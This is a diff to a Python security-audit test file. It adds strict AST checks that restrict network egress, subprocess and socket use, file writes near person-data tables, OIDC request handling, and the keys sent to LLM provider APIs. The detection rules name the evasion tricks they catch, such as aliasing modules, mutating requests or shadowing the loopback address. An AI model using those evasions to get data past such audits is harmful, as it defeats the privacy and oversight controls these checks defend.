+                                and isinstance(cmd_arg.elts[0], ast.Constant)
+                                and cmd_arg.elts[0].value == "bash"
+                                and ast.unparse(cmd_arg.elts[1]) == "str(REPO / 'evals/tranche/run62.sh')"
+                            )
+                        else:
+                            # Including packages/spine/worker.py (exception-type only, ZERO exec!)
+                            ok_sub = False
+                        if not ok_sub:
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: unallowlisted subprocess.{fn.attr}() invocation"
+                            )
                 # Audit importlib calls in the 3 allowlisted eval files
                 if isinstance(fn, ast.Attribute) and fn.attr == "import_module":
                     arg_vals, arg_dyn = (
@@ -2849,24 +3636,25 @@ def scan_python_source(
         tree.body, None, mod_str_env, mod_seq_env, mod_alias_env, module_alias_names
     )
 
-    # ── Pass C: Invariant D — Person-Data Export Guard ──
-    if tree_kind == "packages" and person_tables_referenced and all_writes:
+    # ── Pass C: Invariant D — Closed Positive Persistence / File-Write Allowlist Across ALL packages/ ──
+    if tree_kind == "packages" and all_writes:
         for write_call, path_arg, wkind, enclosing_func in all_writes:
-            # Audited exception 1: `packages/spine/proof/export.py::write_export`
-            if (
-                rel_posix == "packages/spine/proof/export.py"
-                and enclosing_func is not None
-                and enclosing_func.name == "write_export"
-                and wkind == "open"
-            ):
+            fname = enclosing_func.name if enclosing_func is not None else "<module>"
+            # Audited exception 1: exact audited non-tempdir persistence sites
+            if (rel_posix, fname) in ALLOWED_NON_TEMPDIR_PERSISTENCE_SITES:
                 continue
             # Audited exception 2: zero-arg `with tempfile.TemporaryDirectory() as d:`
-            # in audited functions of `worker.py` and `store/anchor.py`!
+            # in audited functions of `worker.py`, `store/anchor.py`, `proof/verify.py`!
             if _is_audited_ephemeral_tempdir_write(rel_posix, enclosing_func, write_call, path_arg):
                 continue
+            tbl_note = (
+                f" (person-data tables {sorted(person_tables_referenced)})"
+                if person_tables_referenced
+                else ""
+            )
             findings.append(
-                f"{rel_posix}:L{write_call.lineno}: Invariant D — file write ({wkind}) "
-                f"in module referencing person-data tables {sorted(person_tables_referenced)}"
+                f"{rel_posix}:L{write_call.lineno}: Invariant D — unallowlisted persistence/file write ({wkind}) "
+                f"in {fname}(){tbl_note}"
             )
 
     return findings
@@ -2876,12 +3664,57 @@ def scan_python_source(
 # 5. Dedicated Fail-Closed AST Audits for All 5 Audited Non-Model Egress Seams
 # ---------------------------------------------------------------------------
 
+def _check_exact_seam_imports(
+    tree: ast.AST,
+    rel_posix: str,
+    *,
+    gated_roots: frozenset[str],
+    allowed_import_forms: frozenset[str],
+    allowed_from_forms: frozenset[tuple[str, tuple[str, ...]]],
+    findings: list[str],
+) -> None:
+    """Enforce exact canonical import forms (no aliasing, no from-import bypasses) for seam modules."""
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Import):
+            for a in node.names:
+                top = a.name.split(".")[0]
+                if top in gated_roots or a.name in gated_roots:
+                    if a.asname is not None or a.name not in allowed_import_forms:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted seam import `import {a.name}"
+                            + (f" as {a.asname}`" if a.asname else "`")
+                        )
+        elif isinstance(node, ast.ImportFrom):
+            mod = node.module or ""
+            top = mod.split(".")[0] if mod else ""
+            names = tuple(a.name for a in node.names)
+            touches = (
+                top in gated_roots
+                or mod in gated_roots
+                or any(n in gated_roots for n in names)
+            )
+            if touches:
+                has_alias = any(a.asname is not None for a in node.names)
+                if has_alias or (mod, names) not in allowed_from_forms:
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: unallowlisted seam from-import `from {mod} import {list(names)}`"
+                    )
+
+
 def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/canary62.py") -> list[str]:
     findings = scan_python_source(source_text, rel_posix, tree_kind="evals", forbid_test_imports=True)
     try:
         tree = ast.parse(source_text, filename=rel_posix)
     except SyntaxError:
         return findings
+
+    _check_exact_seam_imports(
+        tree, rel_posix,
+        gated_roots=frozenset({"urllib", "subprocess", "socket", "http"}),
+        allowed_import_forms=frozenset({"urllib.request", "subprocess"}),
+        allowed_from_forms=frozenset(),
+        findings=findings,
+    )
 
     reachable_fn: ast.FunctionDef | None = None
     for node in tree.body:
@@ -2892,23 +3725,48 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
         findings.append(f"{rel_posix}: missing _reachable() function")
         return findings
 
-    # Ensure NO urllib.request calls exist outside `_reachable`.
+    # Exhaustively audit EVERY reference to `urllib` anywhere in canary62.py (not just Call.func unparse!)
     reachable_nodes = set(ast.walk(reachable_fn))
     for node in ast.walk(tree):
-        if node in reachable_nodes:
-            continue
-        if isinstance(node, ast.Attribute) and isinstance(node.value, ast.Attribute):
-            if (
-                isinstance(node.value.value, ast.Name)
-                and node.value.value.id == "urllib"
-                and node.value.attr == "request"
+        if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "urllib":
+            if node not in reachable_nodes:
+                findings.append(f"{rel_posix}:L{node.lineno}: urllib referenced outside _reachable()")
+
+    # Exhaustively audit EVERY reference to `subprocess` anywhere in canary62.py (catches Popen, aliasing, etc.)
+    subprocess_call_value_ids: set[int] = set()
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Call)
+            and isinstance(node.func, ast.Attribute)
+            and isinstance(node.func.value, ast.Name)
+            and node.func.value.id == "subprocess"
+        ):
+            subprocess_call_value_ids.add(id(node.func.value))
+            if not (
+                node.func.attr == "run"
+                and node.args
+                and isinstance(node.args[0], ast.List)
+                and len(node.args[0].elts) == 2
+                and isinstance(node.args[0].elts[0], ast.Constant)
+                and node.args[0].elts[0].value == "bash"
+                and ast.unparse(node.args[0].elts[1]) == "str(REPO / 'evals/tranche/run62.sh')"
             ):
                 findings.append(
-                    f"{rel_posix}:L{node.lineno}: urllib.request used outside _reachable()"
+                    f"{rel_posix}:L{node.lineno}: unallowlisted subprocess.{node.func.attr}() in canary62.py"
                 )
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id == "subprocess"
+            and id(node) not in subprocess_call_value_ids
+        ):
+            findings.append(
+                f"{rel_posix}:L{node.lineno}: unallowlisted reference/aliasing of subprocess in canary62.py"
+            )
 
     # Inside `_reachable`: exact single GET Request to https://api.fireworks.ai/inference/v1/models
-    # and NO mutation of `req` (e.g., req.full_url = ..., req.data = ..., req.method = ...).
+    # and `req` MUST be referenced ONLY ONCE — strictly as the first arg to `urllib.request.urlopen(req, ...)`.
     req_calls: list[ast.Call] = []
     urlopen_calls: list[ast.Call] = []
     req_var_names: set[str] = set()
@@ -2927,9 +3785,9 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
             elif fn_src == "urllib.request.urlopen":
                 urlopen_calls.append(node)
 
-    if len(req_calls) != 1 or len(urlopen_calls) != 1:
+    if len(req_calls) != 1 or len(urlopen_calls) != 1 or len(req_var_names) != 1:
         findings.append(
-            f"{rel_posix}: _reachable must contain exactly 1 Request and 1 urlopen call"
+            f"{rel_posix}: _reachable must contain exactly 1 Request binding and 1 urlopen call"
         )
         return findings
 
@@ -2951,38 +3809,20 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
         elif kw.arg not in ("headers", "data", "method"):
             findings.append(f"{rel_posix}:L{rc.lineno}: unallowlisted Request kwarg {kw.arg!r}")
 
-    # Refuse ANY attribute mutation or method call on `req` after construction!
-    for node in ast.walk(reachable_fn):
-        if isinstance(node, ast.Assign):
-            for t in node.targets:
-                if isinstance(t, ast.Attribute) and isinstance(t.value, ast.Name) and t.value.id in req_var_names:
-                    findings.append(
-                        f"{rel_posix}:L{node.lineno}: forbidden mutation of Request attribute .{t.attr}"
-                    )
-        if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
-            if isinstance(node.func.value, ast.Name) and node.func.value.id in req_var_names:
-                findings.append(
-                    f"{rel_posix}:L{node.lineno}: forbidden method call on Request object .{node.func.attr}()"
-                )
-
     uc = urlopen_calls[0]
     if not (uc.args and isinstance(uc.args[0], ast.Name) and uc.args[0].id in req_var_names):
         findings.append(f"{rel_posix}:L{uc.lineno}: urlopen must pass the audited Request variable")
+        return findings
 
-    # Audit subprocess.run calls in canary62.py
-    for node in ast.walk(tree):
-        if isinstance(node, ast.Call) and ast.unparse(node.func) == "subprocess.run":
-            if not (
-                node.args
-                and isinstance(node.args[0], ast.List)
-                and len(node.args[0].elts) == 2
-                and isinstance(node.args[0].elts[0], ast.Constant)
-                and node.args[0].elts[0].value == "bash"
-                and "run62.sh" in ast.unparse(node.args[0].elts[1])
-            ):
-                findings.append(
-                    f"{rel_posix}:L{node.lineno}: unallowlisted subprocess.run in canary62.py"
-                )
+    # Require `req` to appear in Load context ONLY as `uc.args[0]` (blocks `r2 = req`, `req.full_url = ...`, etc.!)
+    req_loads = [
+        n for n in ast.walk(reachable_fn)
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id in req_var_names
+    ]
+    if len(req_loads) != 1 or req_loads[0] is not uc.args[0]:
+        findings.append(
+            f"{rel_posix}: Request variable {sorted(req_var_names)} must be referenced ONLY as urlopen(req, ...)"
+        )
     return findings
 
 
@@ -2993,28 +3833,43 @@ def audit_alert_port_source(source_text: str, rel_posix: str = "packages/spine/o
     except SyntaxError:
         return findings
 
+    _check_exact_seam_imports(
+        tree, rel_posix,
+        gated_roots=frozenset({"socket", "urllib", "http", "subprocess"}),
+        allowed_import_forms=frozenset({"socket"}),
+        allowed_from_forms=frozenset(),
+        findings=findings,
+    )
+
+    allowed_socket_name_ids: set[int] = set()
     socket_calls = 0
     for node in ast.walk(tree):
         if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
             if isinstance(node.func.value, ast.Name) and node.func.value.id == "socket":
-                if node.func.attr != "socket":
-                    findings.append(
-                        f"{rel_posix}:L{node.lineno}: forbidden socket.{node.func.attr}() in alert_port.py"
-                    )
-                    continue
-                socket_calls += 1
                 if (
-                    len(node.args) != 2
-                    or node.keywords
-                    or ast.unparse(node.args[0]) != "socket.AF_UNIX"
-                    or ast.unparse(node.args[1]) != "socket.SOCK_STREAM"
+                    node.func.attr == "socket"
+                    and len(node.args) == 2
+                    and not node.keywords
+                    and ast.unparse(node.args[0]) == "socket.AF_UNIX"
+                    and ast.unparse(node.args[1]) == "socket.SOCK_STREAM"
                 ):
+                    socket_calls += 1
+                    allowed_socket_name_ids.add(id(node.func.value))
+                    allowed_socket_name_ids.add(id(node.args[0].value))
+                    allowed_socket_name_ids.add(id(node.args[1].value))
+                else:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: alert_port.py must only call socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)"
                     )
-        # Forbid rebinding `socket` module to an alias
-        if isinstance(node, ast.Assign) and isinstance(node.value, ast.Name) and node.value.id == "socket":
-            findings.append(f"{rel_posix}:L{node.lineno}: forbidden aliasing of socket module")
+    # Refuse ANY other Load reference to `socket` (catches `s = socket`, `socket.create_connection`, etc.)
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id == "socket"
+            and id(node) not in allowed_socket_name_ids
+        ):
+            findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted socket reference in alert_port.py")
     if socket_calls == 0:
         findings.append(f"{rel_posix}: expected audited socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)")
     return findings
@@ -3026,6 +3881,14 @@ def audit_wire_transport_source(source_text: str, rel_posix: str = "packages/spi
         tree = ast.parse(source_text, filename=rel_posix)
     except SyntaxError:
         return findings
+
+    _check_exact_seam_imports(
+        tree, rel_posix,
+        gated_roots=frozenset({"socket", "urllib", "http", "subprocess"}),
+        allowed_import_forms=frozenset({"socket"}),
+        allowed_from_forms=frozenset(),
+        findings=findings,
+    )
 
     loopback_defs: list[str] = []
     for stmt in tree.body:
@@ -3039,28 +3902,40 @@ def audit_wire_transport_source(source_text: str, rel_posix: str = "packages/spi
     if loopback_defs != ["127.0.0.1"]:
         findings.append(f"{rel_posix}: LOOPBACK must be defined exactly once as '127.0.0.1'")
 
-    # Ensure LOOPBACK is never rebound anywhere else in the module
-    rebinds = sum(
-        1 for n in ast.walk(tree)
-        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "LOOPBACK"
-    )
+    # Check ALL binding forms for LOOPBACK shadowing: Name(Store), ast.arg, MatchAs/Star/Mapping, ExceptHandler!
+    rebinds = 0
+    for n in ast.walk(tree):
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "LOOPBACK":
+            rebinds += 1
+        elif isinstance(n, ast.arg) and n.arg == "LOOPBACK":
+            rebinds += 1
+        elif isinstance(n, ast.MatchAs) and n.name == "LOOPBACK":
+            rebinds += 1
+        elif isinstance(n, ast.MatchStar) and n.name == "LOOPBACK":
+            rebinds += 1
+        elif isinstance(n, ast.MatchMapping) and n.rest == "LOOPBACK":
+            rebinds += 1
+        elif isinstance(n, ast.ExceptHandler) and n.name == "LOOPBACK":
+            rebinds += 1
     if rebinds != 1:
-        findings.append(f"{rel_posix}: LOOPBACK must never be reassigned")
+        findings.append(f"{rel_posix}: LOOPBACK must never be reassigned or shadowed (found {rebinds} bindings)")
 
+    allowed_socket_name_ids: set[int] = set()
     connect_calls = 0
     for node in ast.walk(tree):
         if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
             if isinstance(node.func.value, ast.Name) and node.func.value.id == "socket":
-                if node.func.attr != "socket":
-                    findings.append(
-                        f"{rel_posix}:L{node.lineno}: forbidden socket.{node.func.attr}() in wire_transport.py"
-                    )
-                elif (
-                    len(node.args) != 2
-                    or node.keywords
-                    or ast.unparse(node.args[0]) != "socket.AF_INET"
-                    or ast.unparse(node.args[1]) != "socket.SOCK_STREAM"
+                if (
+                    node.func.attr == "socket"
+                    and len(node.args) == 2
+                    and not node.keywords
+                    and ast.unparse(node.args[0]) == "socket.AF_INET"
+                    and ast.unparse(node.args[1]) == "socket.SOCK_STREAM"
                 ):
+                    allowed_socket_name_ids.add(id(node.func.value))
+                    allowed_socket_name_ids.add(id(node.args[0].value))
+                    allowed_socket_name_ids.add(id(node.args[1].value))
+                else:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: wire_transport.py must only call socket.socket(socket.AF_INET, socket.SOCK_STREAM)"
                     )
@@ -3081,6 +3956,14 @@ def audit_wire_transport_source(source_text: str, rel_posix: str = "packages/spi
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: wire_transport connect() must target (LOOPBACK, port) only"
                     )
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id == "socket"
+            and id(node) not in allowed_socket_name_ids
+        ):
+            findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted socket reference in wire_transport.py")
     if connect_calls != 1:
         findings.append(f"{rel_posix}: expected exactly 1 audited LOOPBACK connect() call, found {connect_calls}")
     return findings
@@ -3102,6 +3985,21 @@ def audit_oidc_and_session_source(
     except SyntaxError:
         return findings
 
+    _check_exact_seam_imports(
+        oidc_tree, oidc_path,
+        gated_roots=frozenset({"urllib", "socket", "http", "subprocess"}),
+        allowed_import_forms=frozenset({"urllib.error", "urllib.parse", "urllib.request"}),
+        allowed_from_forms=frozenset(),
+        findings=findings,
+    )
+    _check_exact_seam_imports(
+        sess_tree, session_path,
+        gated_roots=frozenset({"oidc", "packages.spine.api.oidc", "urllib", "socket", "http", "subprocess"}),
+        allowed_import_forms=frozenset(),
+        allowed_from_forms=frozenset({("packages.spine.api", ("oidc",))}),
+        findings=findings,
+    )
+
     # 1. Audit oidc.py: ONLY _fetch may invoke urllib.request.Request / _OPENER.open,
     #    and _fetch MUST call _assert_reachable(url) first; NO urllib.request.urlopen!
     fetch_fn: ast.FunctionDef | None = None
@@ -3116,7 +4014,6 @@ def audit_oidc_and_session_source(
     if fetch_fn is None:
         findings.append(f"{oidc_path}: missing _fetch()")
     else:
-        # First non-docstring statement of _fetch must be `_assert_reachable(url)`
         body_stmts = [
             s for i, s in enumerate(fetch_fn.body) if not _is_docstring_expr(s, i)
         ]
@@ -3128,7 +4025,6 @@ def audit_oidc_and_session_source(
         ):
             findings.append(f"{oidc_path}: _fetch() must call _assert_reachable(url) as its first statement")
 
-        # Verify `url` is never reassigned inside _fetch
         if any(
             isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "url"
             for n in ast.walk(fetch_fn)
@@ -3136,15 +4032,26 @@ def audit_oidc_and_session_source(
             findings.append(f"{oidc_path}: _fetch() must not reassign url after _assert_reachable(url)")
 
         fetch_nodes = set(ast.walk(fetch_fn))
+        # Audit EVERY `urllib.request.*` reference across oidc.py
         for node in ast.walk(oidc_tree):
+            if (
+                isinstance(node, ast.Attribute)
+                and isinstance(node.value, ast.Attribute)
+                and isinstance(node.value.value, ast.Name)
+                and node.value.value.id == "urllib"
+                and node.value.attr == "request"
+            ):
+                if node.attr == "urlopen":
+                    findings.append(f"{oidc_path}:L{node.lineno}: forbidden urllib.request.urlopen")
+                elif node.attr == "Request" and node not in fetch_nodes:
+                    findings.append(f"{oidc_path}:L{node.lineno}: urllib.request.Request outside _fetch()")
+                elif node.attr not in ("build_opener", "HTTPRedirectHandler", "Request"):
+                    findings.append(f"{oidc_path}:L{node.lineno}: unallowlisted urllib.request.{node.attr}")
             if isinstance(node, ast.Call):
                 fn_src = ast.unparse(node.func)
-                if fn_src == "urllib.request.urlopen":
-                    findings.append(f"{oidc_path}:L{node.lineno}: forbidden urllib.request.urlopen (must use no-redirect _OPENER)")
-                if fn_src in ("urllib.request.Request", "_OPENER.open") and node not in fetch_nodes:
-                    findings.append(f"{oidc_path}:L{node.lineno}: {fn_src} used outside _fetch()")
+                if fn_src == "_OPENER.open" and node not in fetch_nodes:
+                    findings.append(f"{oidc_path}:L{node.lineno}: _OPENER.open used outside _fetch()")
                 if isinstance(node.func, ast.Name) and node.func.id == "_fetch":
-                    # Check enclosing function
                     enclosing = next(
                         (nm for nm, fn in func_map.items() if any(sub is node for sub in ast.walk(fn))),
                         None,
@@ -3152,14 +4059,28 @@ def audit_oidc_and_session_source(
                     if enclosing not in allowed_fetch_callers:
                         findings.append(f"{oidc_path}:L{node.lineno}: _fetch() called from unallowlisted function {enclosing!r}")
 
-    # 2. Audit session.py: every oidc.discover / exchange_code / fetch_jwks call must use
-    #    prov = oidc.provider() and doc = oidc.discover(prov.issuer) (NEVER arbitrary URL/dict)!
-    for stmt in sess_tree.body:
-        if not isinstance(stmt, (ast.FunctionDef, ast.AsyncFunctionDef)):
-            continue
+    # 2. Audit ENTIRE session.py AST (top-level, nested defs, classes, lambdas, etc.)!
+    #    Forbid aliasing `oidc`, forbid any mutating call/op on `doc`, and require every
+    #    `oidc.discover`/`exchange_code`/`fetch_jwks`/`authorization_url` to pass unmodified
+    #    `prov.issuer` / `doc` from `oidc.provider()` / `oidc.discover(prov.issuer)`!
+    oidc_attr_value_ids: set[int] = set()
+    for node in ast.walk(sess_tree):
+        if isinstance(node, ast.Attribute) and isinstance(node.value, ast.Name) and node.value.id == "oidc":
+            oidc_attr_value_ids.add(id(node.value))
+    for node in ast.walk(sess_tree):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id == "oidc"
+            and id(node) not in oidc_attr_value_ids
+        ):
+            findings.append(f"{session_path}:L{node.lineno}: forbidden aliasing/bare reference to oidc module")
+
+    def _audit_session_scope(scope_node: ast.AST) -> None:
         prov_vars: set[str] = set()
         doc_vars: set[str] = set()
-        for node in ast.walk(stmt):
+        # Collect only direct statements of this scope (nested defs get audited recursively too)
+        for node in ast.walk(scope_node):
             if isinstance(node, ast.Assign) and isinstance(node.value, ast.Call):
                 fsrc = ast.unparse(node.value.func)
                 if fsrc == "oidc.provider":
@@ -3171,8 +4092,7 @@ def audit_oidc_and_session_source(
                         if isinstance(t, ast.Name):
                             doc_vars.add(t.id)
 
-        # Refuse any mutation of doc_vars (e.g. `doc["token_endpoint"] = ...`) or rebinding
-        for node in ast.walk(stmt):
+        for node in ast.walk(scope_node):
             if isinstance(node, ast.Assign):
                 for t in node.targets:
                     if isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in doc_vars:
@@ -3185,9 +4105,20 @@ def audit_oidc_and_session_source(
                         findings.append(
                             f"{session_path}:L{node.lineno}: forbidden rebinding of OIDC discovery doc {t.id!r}"
                         )
-
-        for node in ast.walk(stmt):
-            if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+                    if isinstance(node.value, ast.Name) and node.value.id in doc_vars:
+                        findings.append(
+                            f"{session_path}:L{node.lineno}: forbidden aliasing of OIDC discovery doc {node.value.id!r}"
+                        )
+            elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id in doc_vars:
+                findings.append(
+                    f"{session_path}:L{node.lineno}: forbidden augmented mutation of OIDC discovery doc {node.target.id!r}"
+                )
+            elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+                if isinstance(node.func.value, ast.Name) and node.func.value.id in doc_vars:
+                    if node.func.attr in ("update", "setdefault", "pop", "popitem", "clear", "__setitem__"):
+                        findings.append(
+                            f"{session_path}:L{node.lineno}: forbidden mutating call {node.func.value.id}.{node.func.attr}()"
+                        )
                 if isinstance(node.func.value, ast.Name) and node.func.value.id == "oidc":
                     attr = node.func.attr
                     if attr in ("_fetch", "_OPENER"):
@@ -3212,6 +4143,18 @@ def audit_oidc_and_session_source(
                             findings.append(
                                 f"{session_path}:L{node.lineno}: oidc.{attr}() must pass unmodified doc from oidc.discover(prov.issuer)"
                             )
+
+    # Audit every function/method (including nested!) AND module-level statements outside functions
+    func_nodes = [
+        n for n in ast.walk(sess_tree) if isinstance(n, (ast.FunctionDef, ast.AsyncFunctionDef))
+    ]
+    for fn in func_nodes:
+        _audit_session_scope(fn)
+    top_non_funcs = [
+        st for st in sess_tree.body if not isinstance(st, (ast.FunctionDef, ast.AsyncFunctionDef))
+    ]
+    if top_non_funcs:
+        _audit_session_scope(ast.Module(body=top_non_funcs, type_ignores=[]))
     return findings
 
 
@@ -3221,6 +4164,14 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
         tree = ast.parse(source_text, filename=rel_posix)
     except SyntaxError:
         return findings
+
+    _check_exact_seam_imports(
+        tree, rel_posix,
+        gated_roots=frozenset({"urllib", "subprocess", "socket", "http"}),
+        allowed_import_forms=frozenset({"urllib.request", "subprocess"}),
+        allowed_from_forms=frozenset(),
+        findings=findings,
+    )
 
     expected_authorities = (
         ("digicert", "http://timestamp.digicert.com"),
@@ -3260,6 +4211,9 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
     main_nodes = set(ast.walk(main_if)) if main_if is not None else set()
 
     for node in ast.walk(tree):
+        if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "urllib":
+            if node not in stamp_nodes:
+                findings.append(f"{rel_posix}:L{node.lineno}: urllib referenced outside stamp()")
         if isinstance(node, ast.Call):
             fsrc = ast.unparse(node.func)
             if fsrc in ("urllib.request.Request", "urllib.request.urlopen") and node not in stamp_nodes:
@@ -3269,21 +4223,7 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
                     findings.append(f"{rel_posix}:L{node.lineno}: stamp() called outside __main__")
                 elif not (node.args and isinstance(node.args[0], ast.Name) and node.args[0].id == "endpoint"):
                     findings.append(f"{rel_posix}:L{node.lineno}: stamp() must pass endpoint from AUTHORITIES loop")
-            if fsrc == "subprocess.run":
-                if not (
-                    node.args
-                    and isinstance(node.args[0], ast.List)
-                    and len(node.args[0].elts) >= 2
-                    and isinstance(node.args[0].elts[0], ast.Name)
-                    and node.args[0].elts[0].id == "OPENSSL"
-                    and isinstance(node.args[0].elts[1], ast.Constant)
-                    and node.args[0].elts[1].value in ("ts", "cms")
-                ):
-                    findings.append(
-                        f"{rel_posix}:L{node.lineno}: unallowlisted subprocess.run in proof/tsa.py"
-                    )
 
-    # Verify stamp() only POSTs tsq.read_bytes() with application/timestamp-query
     req_calls = [
         n for n in ast.walk(stamp_fn)
         if isinstance(n, ast.Call) and ast.unparse(n.func) == "urllib.request.Request"
@@ -3299,6 +4239,90 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
         if hdr_kw is None or ast.unparse(hdr_kw) != "{'Content-Type': 'application/timestamp-query'}":
             findings.append(f"{rel_posix}: stamp() Request headers must be application/timestamp-query only")
 
+    return findings
+
+
+def audit_provider_source(
+    source_text: str,
+    rel_posix: str = "packages/spine/understand/provider.py",
+) -> list[str]:
+    """Closed positive AST allowlist on `provider.py`'s outbound request `headers` and `body` dicts."""
+    findings = scan_python_source(source_text, rel_posix, tree_kind="packages", forbid_test_imports=True)
+    try:
+        tree = ast.parse(source_text, filename=rel_posix)
+    except SyntaxError:
+        return findings
+
+    factory_rules: dict[str, tuple[frozenset[str], frozenset[str]]] = {
+        "make_anthropic_call": (
+            frozenset({"x-api-key", "anthropic-version", "content-type"}),
+            frozenset({"model", "max_tokens", "stream", "messages", "system"}),
+        ),
+        "make_openai_compat_call": (
+            frozenset({"authorization", "content-type"}),
+            frozenset({"model", "max_completion_tokens", "stream", "stream_options", "messages", "reasoning_effort"}),
+        ),
+    }
+
+    for fn_name, (allowed_hdrs, allowed_body) in factory_rules.items():
+        fn = next(
+            (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == fn_name),
+            None,
+        )
+        if fn is None:
+            findings.append(f"{rel_posix}: missing {fn_name}()")
+            continue
+        for node in ast.walk(fn):
+            # Audit dict literal assignments to `headers` or `body`
+            if isinstance(node, ast.Assign):
+                for t in node.targets:
+                    if isinstance(t, ast.Name) and t.id in ("headers", "body"):
+                        allowed = allowed_hdrs if t.id == "headers" else allowed_body
+                        if not isinstance(node.value, ast.Dict):
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: {fn_name} `{t.id}` must be a static dict literal"
+                            )
+                            continue
+                        for k_node, v_node in zip(node.value.keys, node.value.values):
+                            if k_node is None:
+                                findings.append(
+                                    f"{rel_posix}:L{node.lineno}: forbidden **unpack in {fn_name} `{t.id}`"
+                                )
+                                continue
+                            if not (isinstance(k_node, ast.Constant) and isinstance(k_node.value, str)):
+                                findings.append(
+                                    f"{rel_posix}:L{node.lineno}: non-literal key in {fn_name} `{t.id}`"
+                                )
+                                continue
+                            if k_node.value.lower() not in allowed:
+                                findings.append(
+                                    f"{rel_posix}:L{node.lineno}: unallowlisted {fn_name} `{t.id}` key {k_node.value!r}"
+                                )
+                            if t.id == "body" and k_node.value == "stream_options":
+                                if ast.unparse(v_node) != "{'include_usage': True}":
+                                    findings.append(
+                                        f"{rel_posix}:L{node.lineno}: stream_options must be exact {{'include_usage': True}}"
+                                    )
+                    elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in ("headers", "body"):
+                        allowed = allowed_hdrs if t.value.id == "headers" else allowed_body
+                        if not (isinstance(t.slice, ast.Constant) and isinstance(t.slice.value, str)):
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: non-literal subscript store on {fn_name} `{t.value.id}`"
+                            )
+                        elif t.slice.value.lower() not in allowed:
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: unallowlisted subscript store {t.value.id}[{t.slice.value!r}]"
+                            )
+            elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+                if isinstance(node.func.value, ast.Name) and node.func.value.id in ("headers", "body"):
+                    if node.func.attr in ("update", "setdefault", "__setitem__"):
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden {node.func.value.id}.{node.func.attr}() in {fn_name}"
+                        )
+            elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id in ("headers", "body"):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of `{node.target.id}` in {fn_name}"
+                )
     return findings
 
 
@@ -3330,6 +4354,21 @@ def scan_packages_tree(root: pathlib.Path = REPO_ROOT) -> list[str]:
 
 def scan_evals_tree(root: pathlib.Path = REPO_ROOT) -> list[str]:
     findings: list[str] = []
+    # Closed allowlist of ALL shell / executable non-Python scripts under evals/
+    evals_dir = root / "evals"
+    if evals_dir.exists():
+        for p in sorted(evals_dir.rglob("*")):
+            if not p.is_file() or "__pycache__" in p.parts:
+                continue
+            rel_posix = p.relative_to(root).as_posix()
+            is_shell_or_exec = (
+                p.suffix.lower() in (".sh", ".bash", ".zsh", ".command")
+                or (bool(p.stat().st_mode & 0o111) and p.suffix.lower() != ".py")
+            )
+            if is_shell_or_exec and rel_posix not in ALLOWED_EVALS_SHELL_SCRIPTS:
+                findings.append(
+                    f"{rel_posix}: unallowlisted shell/executable script under evals/"
+                )
     for path in iter_evals_python(root):
         rel_posix = path.relative_to(root).as_posix()
         findings.extend(
@@ -3550,6 +4589,10 @@ class TestLiveRepoNoSilentModelTraining(unittest.TestCase):
             audit_tsa_source((REPO_ROOT / "packages/spine/proof/tsa.py").read_text(encoding="utf-8")),
             [],
         )
+        self.assertEqual(
+            audit_provider_source((REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")),
+            [],
+        )
 
     def test_live_router_providers_egress_allowlist_exact(self) -> None:
         tree = ast.parse(
@@ -3592,14 +4635,11 @@ class TestRuntimeWireAndPipelineBoundaries(unittest.TestCase):
             "messages", "reasoning_effort",
         })
 
-        try:
-            from packages.spine.understand import router
-            from packages.spine.understand.runs import Prompt
-            has_full_deps = True
-        except ModuleNotFoundError:
-            has_full_deps = False
+        has_full_deps = importlib.util.find_spec("pydantic") is not None
 
         if has_full_deps:
